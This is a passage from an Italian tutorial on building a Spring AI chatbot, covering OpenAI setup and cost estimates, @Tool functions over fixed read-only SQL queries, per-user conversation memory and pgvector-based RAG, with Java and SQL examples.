+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">decision</span><span class="p">.</span><span class="na">route</span><span class="p">()</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="kc">null</span><span class="w"> </span><span class="o">?</span><span class="w"> </span><span class="n">Route</span><span class="p">.</span><span class="na">OUT_OF_SCOPE</span><span class="w"> </span><span class="p">:</span><span class="w"> </span><span class="n">decision</span><span class="p">.</span><span class="na">route</span><span class="p">();</span>
+<span class="p">}</span>
+</pre></div>
+<h3 id="g2-t3">3. Configurare OpenAI</h3>
+<div class="tbl"><table><thead><tr><th>Proprietà</th><th>Variabile</th><th>Nota</th></tr></thead><tbody><tr><td><code>spring.ai.openai.api-key</code></td><td><code>OPENAI_API_KEY</code></td><td>mai nel repository; se manca l'applicazione parte e le funzioni AI rispondono 503</td></tr><tr><td><code>spring.ai.openai.base-url</code></td><td><code>OPENAI_BASE_URL</code></td><td>**deve terminare con <code>/v1</code>** (vedi sotto)</td></tr><tr><td><code>spring.ai.openai.chat.model</code></td><td><code>OPENAI_CHAT_MODEL</code></td><td>predefinito <code>gpt-6-luna</code>; cambialo senza toccare il codice</td></tr><tr><td><code>spring.ai.openai.embedding.model</code></td><td><code>OPENAI_EMBEDDING_MODEL</code></td><td><code>text-embedding-3-small</code>, 1536 dimensioni</td></tr></tbody></table></div>
+<div class="box warn"><p class="box-title">Un'osservazione che costa un'ora di prove</p><p>Con l'SDK ufficiale di OpenAI usato da Spring AI 2.0.3 la richiesta parte da <code>base-url + /chat/completions</code>: <strong>nessun <code>/v1</code> viene aggiunto</strong>. Quindi <code>OPENAI_BASE_URL</code> è <code>https://api.openai.com/v1</code> e non <code>https://api.openai.com</code>. L'osservazione viene da un server di prova che registrava i percorsi ricevuti; contro il servizio reale non è stata verificata: è il primo controllo da fare con la chiave.</p></div>
+<p><strong>Temperatura.</strong> Nei modelli della famiglia gpt-5 il parametro <code>temperature</code> non è supportato (lo dice la documentazione di Spring AI): il progetto non ne imposta nessuna. Per ridurre la variabilità si lavora su prompt, strumenti e controlli, non su un parametro.</p>
+<h3 id="g2-t4">4. Prompt come file, non come stringhe nel codice</h3>
+<p>I prompt di sistema stanno in <code>src/main/resources/prompts/*.txt</code> e si caricano con una piccola classe (<code>Prompts.load</code>) che sostituisce <code>{today}</code>, <code>{from}</code>, <code>{to}</code>. Si evita così il motore di template di Spring AI (StringTemplate), che tratta le graffe come segnaposto e rovinerebbe un testo con esempi JSON. I messaggi si passano con <code>.messages(...)</code>, già composti. Vantaggio collaterale: un prompt diventa un file leggibile e modificabile con una revisione di codice, senza ricompilare logica.</p>
+<p>Nei template di messaggio di Spring AI i segnaposto sono <code>{nome}</code>, non <code>{{nome}}</code> come nel <code>PromptTemplate</code> della guida E o in LangChain4j.</p>
+<h3 id="g2-t5">5. Costo: fare i conti prima</h3>
+<p>Un modello a pagamento si governa con un budget, non con la speranza. Prezzi pubblicati alla data di consegna (verificati l'11–12 dicembre 2026; controllali prima di fidarti): <code>gpt-6-luna</code> 0,10 $ per milione di token in ingresso e 0,50 $ in uscita; <code>text-embedding-3-small</code> 0,02 $ per milione di token.</p>
+<div class="tbl"><table><thead><tr><th>Ipotesi</th><th>Valore</th></tr></thead><tbody><tr><td>Token in ingresso per domanda (prompt, strumenti, risultati)</td><td>3.000 (stima prudente)</td></tr><tr><td>Token in uscita per domanda</td><td>500 (stima)</td></tr><tr><td>Costo per domanda</td><td>3.000 × 0,10 / 10⁶ + 500 × 0,50 / 10⁶ ≈ <strong>0,00055 $</strong></td></tr><tr><td>Con il limite di 20 domande al giorno per utente</td><td>≈ <strong>0,011 $ al giorno</strong> per utente</td></tr><tr><td>Indicizzare i 12 frammenti dei documenti</td><td>meno di 0,0001 $ (poche migliaia di token a 0,02 $ per milione)</td></tr></tbody></table></div>
+<p>Sono stime con ipotesi dichiarate, non misure: il consumo reale si legge nella pagina di utilizzo del provider. Il punto è l'ordine di grandezza: un esercizio con quota giornaliera costa centesimi, ma senza quota un ciclo che richiama il modello per errore può costare molto di più. La quota è una difesa economica, oltre che didattica.</p>
+<h2 id="g3">G3 · Tool calling con @Tool</h2>
+<div class="box info"><p class="box-title">In breve</p><p>Con il <em>tool calling</em> il modello non esegue nulla: <strong>chiede</strong> che venga chiamata una funzione Java con certi argomenti; il programma la esegue e gli rimanda il risultato. Spring AI trasforma i metodi annotati con <code>@Tool</code> nella descrizione che il modello vede e gestisce il ciclo di richieste. Ciò che Spring AI non decide per te sono i <strong>confini</strong>: chi può chiamare che cosa, con quali permessi sul database, con quali limiti.</p></div>
+<h3 id="g3-t1">1. @Tool e @ToolParam</h3>
+<p>La <code>description</code> di uno strumento è l'unica cosa che il modello legge per decidere se usarlo: va scritta come un'istruzione per un collega che non conosce il codice («chiamala quando conosci solo la città»). Gli argomenti arrivano come stringhe: <strong>validali tu</strong> e restituisci un errore leggibile, così il modello può correggersi.</p>
+<p class="code-title">SalesTools.java · monthly_revenue</p>
+<div class="hl"><pre><span></span><span class="nd">@Tool</span><span class="p">(</span><span class="n">description</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"Fatturato di un negozio in un mese, con la variazione percentuale sul mese precedente (se esiste)."</span><span class="p">)</span>
+<span class="kd">public</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="nf">monthly_revenue</span><span class="p">(</span><span class="nd">@ToolParam</span><span class="p">(</span><span class="n">description</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"codice del negozio, per esempio S1"</span><span class="p">)</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">storeId</span><span class="p">,</span>
+<span class="w">                              </span><span class="nd">@ToolParam</span><span class="p">(</span><span class="n">description</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"mese nel formato AAAA-MM, per esempio 2026-11"</span><span class="p">)</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">month</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">evidence</span><span class="p">.</span><span class="na">call</span><span class="p">();</span>
+<span class="w">    </span><span class="n">YearMonth</span><span class="w"> </span><span class="n">ym</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">parse</span><span class="p">(</span><span class="n">month</span><span class="p">);</span>
+<span class="w">    </span><span class="n">List</span><span class="o">&lt;</span><span class="n">MonthOverMonth</span><span class="o">&gt;</span><span class="w"> </span><span class="n">rows</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">analytics</span><span class="p">.</span><span class="na">monthOverMonth</span><span class="p">().</span><span class="na">stream</span><span class="p">()</span>
+<span class="w">            </span><span class="p">.</span><span class="na">filter</span><span class="p">(</span><span class="n">m</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">m</span><span class="p">.</span><span class="na">storeId</span><span class="p">().</span><span class="na">equalsIgnoreCase</span><span class="p">(</span><span class="n">storeId</span><span class="p">)</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">YearMonth</span><span class="p">.</span><span class="na">from</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">month</span><span class="p">()).</span><span class="na">equals</span><span class="p">(</span><span class="n">ym</span><span class="p">)).</span><span class="na">toList</span><span class="p">();</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">rows</span><span class="p">.</span><span class="na">isEmpty</span><span class="p">())</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="s">"ERRORE: nessun dato per il negozio "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">storeId</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">" nel mese "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">ym</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">". Controlla il codice con list_stores."</span><span class="p">;</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="n">MonthOverMonth</span><span class="w"> </span><span class="n">m</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">rows</span><span class="p">.</span><span class="na">getFirst</span><span class="p">();</span>
+<span class="w">    </span><span class="n">evidence</span><span class="p">.</span><span class="na">number</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">revenue</span><span class="p">());</span>
+<span class="w">    </span><span class="n">evidence</span><span class="p">.</span><span class="na">number</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">rank</span><span class="p">());</span>
+<span class="w">    </span><span class="n">StringBuilder</span><span class="w"> </span><span class="n">sb</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">StringBuilder</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">storeId</span><span class="p">()</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">" "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">ym</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">": fatturato "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">euro</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">revenue</span><span class="p">())</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">", posizione "</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">m</span><span class="p">.</span><span class="na">rank</span><span class="p">()</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s">" su 5"</span><span class="p">);</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">hasChange</span><span class="p">())</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">evidence</span><span class="p">.</span><span class="na">percentage</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="na">changePct</span><span class="p">());</span>
+<span class="w">        </span><span class="n">sb</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">", variazione sul mese precedente "</span><span class="p">).</span><span class="na">append</span><span class="p">(</span><span class="n">String</span><span class="p">.</span><span class="na">format</span><span class="p">(</span><span class="n">Locale</span><span class="p">.</span><span class="na">ITALY</span><span class="p">,</span><span class="w"> </span><span class="s">"%+.2f%%"</span><span class="p">,</span><span class="w"> </span><span class="n">m</span><span class="p">.</span><span class="na">changePct</span><span class="p">()));</span>
+<span class="w">    </span><span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">sb</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">", nessun mese precedente per il confronto"</span><span class="p">);</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">sb</span><span class="p">.</span><span class="na">toString</span><span class="p">();</span>
+<span class="p">}</span>
+</pre></div>
+<p>Tre dettagli di questo metodo valgono più di molta teoria: (1) un errore <strong>dice che cosa fare</strong> («controlla il codice con <code>list_stores</code>»); (2) ogni numero restituito viene registrato in <code>Evidence</code> (vedi G6); (3) il risultato è una stringa già formattata, perché il modello deve solo <em>riportare</em> le cifre, non calcolarle.</p>
+<h3 id="g3-t2">2. Il ciclo di chiamate</h3>
+<p>In Spring AI 2.0 il ciclo è gestito da <code>ToolCallingAdvisor</code>, registrato automaticamente nel <code>ChatClient</code>: è l'equivalente del ciclo della classe <code>Agent</code> della guida F. L'opzione <code>returnDirect = true</code> su un <code>@Tool</code> restituisce il risultato direttamente al chiamante, senza un ulteriore passaggio dal modello.</p>
+<div class="mermaid-wrap"><pre class="mermaid">
+sequenceDiagram
+    participant S as ChatService
+    participant C as ChatClient
+    participant M as Modello
+    participant T as SalesTools
+    participant D as PostgreSQL (agent_ro)
+    S->>C: prompt + strumenti di questa richiesta
+    C->>M: messaggi + descrizione degli strumenti
+    M-->>C: «chiama monthly_revenue(S1, 2026-11)»
+    C->>T: monthly_revenue("S1", "2026-11")
+    T->>D: SELECT (query fissa, sola lettura)
+    D-->>T: righe
+    T-->>C: «S1 2026-11: fatturato 78.659,48 €, posizione 1 su 5»
+    C->>M: risultato dello strumento
+    M-->>C: risposta finale in Markdown
+    C-->>S: testo
+</pre></div>
+<h3 id="g3-t3">3. Strumenti creati a ogni richiesta</h3>
+<p>Un errore comune è registrare gli strumenti come bean singleton (<code>@Component</code>): è comodo ma condivide lo stato tra tutti gli utenti. Qui gli strumenti sono <strong>oggetti creati a ogni richiesta</strong>, con l'oggetto <code>Evidence</code> di quella richiesta e, per la memoria dell'agente, il nome dell'utente corrente. Il nome dell'utente lo decide il codice, <strong>mai il modello</strong>: uno strumento <code>remember(key, value)</code> non ha un parametro «utente».</p>
+<p class="code-title">ChatService.java · gli strumenti di una richiesta</p>
+<div class="hl"><pre><span></span><span class="n">Evidence</span><span class="w"> </span><span class="n">evidence</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">Evidence</span><span class="p">();</span>
+<span class="n">List</span><span class="o">&lt;</span><span class="n">Object</span><span class="o">&gt;</span><span class="w"> </span><span class="n">tools</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">ArrayList</span><span class="o">&lt;&gt;</span><span class="p">();</span>
+<span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">route</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">Route</span><span class="p">.</span><span class="na">DATA</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="n">route</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">Route</span><span class="p">.</span><span class="na">BOTH</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">tools</span><span class="p">.</span><span class="na">add</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">SalesTools</span><span class="p">(</span><span class="n">readOnlyAnalytics</span><span class="p">,</span><span class="w"> </span><span class="n">readOnlyJdbc</span><span class="p">,</span><span class="w"> </span><span class="n">evidence</span><span class="p">));</span>
+<span class="p">}</span>
+<span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">route</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">Route</span><span class="p">.</span><span class="na">POLICY</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="n">route</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">Route</span><span class="p">.</span><span class="na">BOTH</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">tools</span><span class="p">.</span><span class="na">add</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">DocTools</span><span class="p">(</span><span class="n">readOnlyStore</span><span class="p">,</span><span class="w"> </span><span class="n">evidence</span><span class="p">,</span><span class="w"> </span><span class="n">props</span><span class="p">.</span><span class="na">rag</span><span class="p">().</span><span class="na">topK</span><span class="p">(),</span><span class="w"> </span><span class="n">props</span><span class="p">.</span><span class="na">rag</span><span class="p">().</span><span class="na">minScore</span><span class="p">(),</span>
+<span class="w">            </span><span class="p">()</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">readOnlyJdbc</span><span class="p">.</span><span class="na">sql</span><span class="p">(</span><span class="s">"SELECT EXISTS (SELECT 1 FROM doc_chunks)"</span><span class="p">).</span><span class="na">query</span><span class="p">(</span><span class="n">Boolean</span><span class="p">.</span><span class="na">class</span><span class="p">).</span><span class="na">single</span><span class="p">()));</span>
+<span class="p">}</span>
+<span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">mode</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">Mode</span><span class="p">.</span><span class="na">AGENT</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">tools</span><span class="p">.</span><span class="na">add</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">MemoryTools</span><span class="p">(</span><span class="n">jdbc</span><span class="p">,</span><span class="w"> </span><span class="n">username</span><span class="p">));</span>
+<span class="p">}</span>
+</pre></div>
+<h3 id="g3-t4">4. Query fisse o SQL scritto dal modello</h3>
+<p>La scelta di progetto è la più importante di tutta la guida. Il modello può scrivere lui la query (text-to-SQL) oppure scegliere tra funzioni con query scritte da te.</p>
+<div class="tbl"><table><thead><tr><th></th><th>Query fisse (@Tool) — scelta del progetto</th><th>SQL scritto dal modello</th></tr></thead><tbody><tr><td><strong>Pro</strong></td><td>insieme finito di risposte possibili, ciascuna testabile; il modello non vede lo schema; nessuna query può uscire dal perimetro</td><td>copre domande imprevedibili; poco codice da scrivere</td></tr><tr><td><strong>Contro</strong></td><td>ogni nuova domanda richiede un nuovo strumento; il modello può scegliere lo strumento sbagliato</td><td>impossibile dimostrare la sicurezza di una query generata; costo e latenza variabili; i permessi del database diventano l'unica difesa</td></tr><tr><td><strong>Quando</strong></td><td>applicazioni con dati sensibili o utenti non fidati</td><td>esplorazione interna su un database di sola lettura con dati non sensibili</td></tr></tbody></table></div>
+<p>Anche con query fisse, <strong>l'utente del database a sola lettura resta obbligatorio</strong>: se domani qualcuno aggiunge uno strumento con un difetto, il database è l'ultima barriera (G6 e G7).</p>
+<h3 id="g3-t5">5. Ciò che Spring AI non decide per te</h3>
+<ul><li><strong>Permessi</strong>: l'utente del database usato dagli strumenti dev'essere di sola lettura e limitato alle sole relazioni necessarie.</li><li><strong>Validazione degli argomenti</strong>: il modello può passare date inesistenti, codici sbagliati, valori enormi.</li><li><strong>Limiti sui risultati</strong>: un risultato di 10.000 righe nel contesto costa e confonde.</li><li><strong>Conferma umana per le azioni con effetti</strong>: gli strumenti del chatbot sono <em>tutti di lettura</em>; una scrittura (la vendita al banco) non è esposta al modello.</li><li><strong>Registro</strong>: sapere quali strumenti sono stati chiamati, con quali argomenti, è il primo strumento di debug (nel progetto, <code>Evidence.toolCalls()</code>).</li></ul>
+<h2 id="g4">G4 · Memoria della conversazione</h2>
+<div class="box info"><p class="box-title">In breve</p><p>Un modello non ricorda nulla tra una chiamata e l'altra: la «memoria» è la cronologia che il programma rimanda a ogni richiesta. Spring AI la gestisce con un <code>ChatMemory</code> e un advisor; il programma deve decidere <em>di chi</em> è la conversazione, <em>quanto</em> se ne rimanda e <em>che cosa</em> vi entra.</p></div>
+<h3 id="g4-t1">1. ChatMemory e advisor</h3>
+<p class="code-title">Memoria con advisor (ModelGateway.textWithMemory)</p>
+<div class="hl"><pre><span></span><span class="n">ChatClient</span><span class="p">.</span><span class="na">ChatClientRequestSpec</span><span class="w"> </span><span class="n">spec</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">client</span><span class="p">.</span><span class="na">prompt</span><span class="p">().</span><span class="na">messages</span><span class="p">(</span><span class="n">messages</span><span class="p">)</span>
+<span class="w">        </span><span class="p">.</span><span class="na">advisors</span><span class="p">(</span><span class="n">MessageChatMemoryAdvisor</span><span class="p">.</span><span class="na">builder</span><span class="p">(</span><span class="n">memory</span><span class="p">).</span><span class="na">build</span><span class="p">())</span>
+<span class="w">        </span><span class="p">.</span><span class="na">advisors</span><span class="p">(</span><span class="n">a</span><span class="w"> </span><span class="o">-&gt;</span><span class="w"> </span><span class="n">a</span><span class="p">.</span><span class="na">param</span><span class="p">(</span><span class="n">ChatMemory</span><span class="p">.</span><span class="na">CONVERSATION_ID</span><span class="p">,</span><span class="w"> </span><span class="n">conversationId</span><span class="p">));</span><span class="w">   </span><span class="c1">// obbligatorio</span>
+</pre></div>
+<p><code>ChatMemory.CONVERSATION_ID</code> è obbligatorio: senza, la chiamata fallisce con <code>IllegalArgumentException</code>. In un'applicazione con più utenti l'identificativo dev'essere legato all'utente, ed è il codice a deciderlo, mai il modello né un campo libero del client.</p>
+<h3 id="g4-t2">2. Le conversazioni appartengono a qualcuno</h3>
+<p>Nel progetto ogni conversazione ha un proprietario nella tabella <code>chat_conversation</code>. Se un utente presenta l'identificativo di una conversazione che non è sua, la risposta è <strong>404</strong> (non 403): non si rivela nemmeno che esiste. Una conversazione dell'assistente non si riapre come agente, e viceversa. Indovinare un UUID non basta per leggere la cronologia di un altro.</p>
+<h3 id="g4-t3">3. Persistenza: che cosa salva davvero</h3>
+<ul><li>Lo starter <code>spring-ai-starter-model-chat-memory-repository-jdbc</code> salva la cronologia in <code>spring_ai_chat_memory</code>. Lo schema dalla 2.0 include una colonna <code>sequence_id</code> per l'ordinamento (chi migra dalla 1.x deve aggiungerla).</li><li>Il repository JDBC <strong>non salva</strong> i messaggi con le chiamate agli strumenti e le relative risposte (li scarta in silenzio): la memoria persistente contiene solo il dialogo.</li><li>Dalla 2.1.0 la documentazione dichiara <code>ChatMemory</code> deprecato (rimozione prevista nella 3.0.0) in favore di <strong>Session Memory</strong> (<code>spring-ai-session</code>, con <code>SessionAdvisors</code>), che salva tutti i tipi di messaggio e usa tabelle diverse. Questo progetto usa la 2.0.3, dove <code>ChatMemory</code> è l'API corrente; migrando alla 2.1 è un lavoro da mettere in conto.</li></ul>
+<h3 id="g4-t4">4. Che cosa entra nella memoria</h3>
+<p>Scelta del progetto per l'agente (voce 19): la memoria viene riscritta <strong>dopo</strong> i controlli, con la risposta verificata (<code>memory.clear</code> poi <code>add</code>). Così un numero scartato dal controllo non entra nella cronologia da cui il modello ripartirebbe alla domanda successiva. Per l'assistente (voce 21) la cronologia è composta a mano: gli ultimi 6 turni.</p>
+<div class="tbl"><table><thead><tr><th></th><th>Voce 21 · assistente</th><th>Voce 19 · agente</th></tr></thead><tbody><tr><td>Memoria breve</td><td>ultimi 6 turni, ricomposti a ogni domanda</td><td><code>MessageChatMemoryAdvisor</code> su <code>spring_ai_chat_memory</code></td></tr><tr><td>Memoria lunga</td><td>nessuna</td><td><code>remember</code> / <code>recall</code> su <code>agent_memory</code>: preferenze per utente, con scadenza, cancellabili</td></tr><tr><td>Rischio</td><td>pochi: tutto è nel prompt</td><td>la memoria lunga è testo scritto dal modello: va trattata come dato non fidato</td></tr></tbody></table></div>
+<div class="box warn"><p class="box-title">Memoria e riservatezza</p><p>La memoria lunga è dato personale: appartiene all'utente, si può leggere e cancellare (<code>GET /api/chat/memory</code>, <code>DELETE /api/chat/memory/{key}</code>) e scade. Non conservare nella memoria ciò che non serve alla funzione.</p></div>
+<h2 id="g5">G5 · RAG con pgvector</h2>
+<div class="box info"><p class="box-title">In breve</p><p>Il RAG (<em>retrieval-augmented generation</em>) risponde con ciò che sta nei <strong>tuoi documenti</strong>: li spezzi in frammenti, li trasformi in vettori (embedding), li salvi in un database vettoriale; alla domanda cerchi i frammenti più simili e li dai al modello come contesto. Qui il database vettoriale è PostgreSQL con <code>pgvector</code>.</p></div>
+<h3 id="g5-t1">1. Embedding e distanza</h3>
+<p>Un <strong>embedding</strong> è un elenco di numeri (1536 per <code>text-embedding-3-small</code>) che rappresenta il significato di un testo: testi simili hanno vettori vicini. La vicinanza si misura con la <strong>distanza del coseno</strong>. Un indice <strong>HNSW</strong> rende la ricerca veloce a costo di una piccola approssimazione. La dimensione è scritta nel tipo della colonna: <code>vector(1536)</code>. Cambiare modello di embedding con dimensioni diverse significa <strong>ricreare la tabella e reindicizzare tutto</strong>.</p>
+<p class="code-title">V4__doc_chunks.sql</p>
+<div class="hl"><pre><span></span><span class="k">CREATE</span><span class="w"> </span><span class="k">TABLE</span><span class="w"> </span><span class="n">doc_chunks</span><span class="w"> </span><span class="p">(</span>
+<span class="w">    </span><span class="n">id</span><span class="w">        </span><span class="n">UUID</span><span class="w"> </span><span class="k">PRIMARY</span><span class="w"> </span><span class="k">KEY</span><span class="p">,</span>
+<span class="w">    </span><span class="n">content</span><span class="w">   </span><span class="nb">TEXT</span><span class="p">,</span>
+<span class="w">    </span><span class="n">metadata</span><span class="w">  </span><span class="n">JSON</span><span class="p">,</span>
+<span class="w">    </span><span class="n">embedding</span><span class="w"> </span><span class="n">vector</span><span class="p">(</span><span class="mi">1536</span><span class="p">)</span>
+<span class="p">);</span>
+<span class="k">CREATE</span><span class="w"> </span><span class="k">INDEX</span><span class="w"> </span><span class="n">doc_chunks_embedding_idx</span><span class="w"> </span><span class="k">ON</span><span class="w"> </span><span class="n">doc_chunks</span><span class="w"> </span><span class="k">USING</span><span class="w"> </span><span class="n">hnsw</span><span class="w"> </span><span class="p">(</span><span class="n">embedding</span><span class="w"> </span><span class="n">vector_cosine_ops</span><span class="p">);</span>
+</pre></div>
+<h3 id="g5-t2">2. Dai documenti ai frammenti</h3>
+<p>Il <code>Chunker</code> (la classe della guida F, riusata senza modifiche: il codice di dominio in Java puro non dipende dal framework) taglia sui confini naturali, tiene il titolo come intestazione dei frammenti e li sovrappone un poco, così una regola a cavallo del taglio compare intera almeno una volta. Un frammento deve contenere <strong>una sola idea</strong>: se ne contiene tre, la ricerca recupera la media di tre cose.</p>
+<div class="mermaid-wrap"><pre class="mermaid">
+flowchart LR
+    MD["knowledge/company/*.md"] --> CH["Chunker"]
+    CH --> SC["ChunkScreen<br/>scarta testi che sembrano istruzioni"]
+    SC --> EM["Embedding OpenAI"]
+    EM --> DB[("doc_chunks")]
+    Q["Domanda"] --> QE["Embedding della domanda"] --> DB
+    DB -->|"top 4, somiglianza >= soglia"| CTX["Contesto per il modello"]
+</pre></div>
+<h3 id="g5-t3">3. Indicizzazione idempotente</h3>
+<p>Ogni frammento ha un identificativo <strong>deterministico</strong> (UUID derivato dal nome del file e dal numero del frammento): rilanciare l'indicizzazione sostituisce i frammenti invece di duplicarli. L'indicizzazione è una scrittura e la fa solo l'amministratore (voce 20) con l'utente proprietario; la <strong>ricerca</strong> usa l'utente a sola lettura.</p>
+<p class="code-title">AiConfig.java · due VectorStore</p>
+<div class="hl"><pre><span></span><span class="nd">@Bean</span>
+<span class="nd">@Primary</span>
+<span class="kd">public</span><span class="w"> </span><span class="n">VectorStore</span><span class="w"> </span><span class="nf">docVectorStore</span><span class="p">(</span><span class="n">DataSource</span><span class="w"> </span><span class="n">dataSource</span><span class="p">,</span><span class="w"> </span><span class="n">EmbeddingModel</span><span class="w"> </span><span class="n">embeddingModel</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">build</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">JdbcTemplate</span><span class="p">(</span><span class="n">dataSource</span><span class="p">),</span><span class="w"> </span><span class="n">embeddingModel</span><span class="p">);</span>
+<span class="p">}</span>
+</pre></div>
+<p class="code-title">AiConfig.java</p>
+<div class="hl"><pre><span></span><span class="nd">@Bean</span><span class="p">(</span><span class="n">name</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">READ_ONLY_STORE</span><span class="p">)</span>
+<span class="kd">public</span><span class="w"> </span><span class="n">VectorStore</span><span class="w"> </span><span class="nf">readOnlyVectorStore</span><span class="p">(</span><span class="nd">@Qualifier</span><span class="p">(</span><span class="s">"readOnlyDataSource"</span><span class="p">)</span><span class="w"> </span><span class="n">DataSource</span><span class="w"> </span><span class="n">readOnly</span><span class="p">,</span><span class="w"> </span><span class="n">EmbeddingModel</span><span class="w"> </span><span class="n">embeddingModel</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">build</span><span class="p">(</span><span class="k">new</span><span class="w"> </span><span class="n">JdbcTemplate</span><span class="p">(</span><span class="n">readOnly</span><span class="p">),</span><span class="w"> </span><span class="n">embeddingModel</span><span class="p">);</span>
+<span class="p">}</span>
+</pre></div>
+<h3 id="g5-t4">4. QuestionAnswerAdvisor o strumento</h3>
+<p>Spring AI offre <code>QuestionAnswerAdvisor</code> (cerca e inserisce i brani nel prompt: le due pipeline del giorno 29 in poche righe) e, per pipeline più articolate, <code>RetrievalAugmentationAdvisor</code> nel modulo <code>spring-ai-rag</code>. Il progetto sceglie invece uno <strong>strumento</strong> (<code>search_company_docs</code>) per tre motivi:</p>
+<ul><li>il <strong>router</strong> decide <em>prima</em> se cercare nei documenti: una domanda sui numeri non paga una ricerca vettoriale;</li><li>la ricerca registra le <strong>fonti</strong> realmente lette (<code>Evidence.source</code>), e solo quelle si possono citare;</li><li>si può rifiutare la ricerca con un messaggio chiaro quando l'indice è vuoto («esegui la voce 20»).</li></ul>
+<p class="code-title">DocTools.java · search_company_docs</p>
+<div class="hl"><pre><span></span><span class="nd">@Tool</span><span class="p">(</span><span class="n">description</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"Cerca nei documenti aziendali (resi, sconti, orari, inventario, trasferimenti, privacy, cassa, promozioni) "</span>
+<span class="w">        </span><span class="o">+</span><span class="w"> </span><span class="s">"i passaggi che rispondono alla domanda. Restituisce i testi con il nome del documento."</span><span class="p">)</span>
+<span class="kd">public</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="nf">search_company_docs</span><span class="p">(</span><span class="nd">@ToolParam</span><span class="p">(</span><span class="n">description</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s">"la domanda o le parole chiave, in italiano"</span><span class="p">)</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">query</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">evidence</span><span class="p">.</span><span class="na">call</span><span class="p">();</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="o">!</span><span class="n">indexed</span><span class="p">.</span><span class="na">getAsBoolean</span><span class="p">())</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="s">"Nessun documento è stato indicizzato: un amministratore deve eseguire la voce 20 del menu."</span><span class="p">;</span>
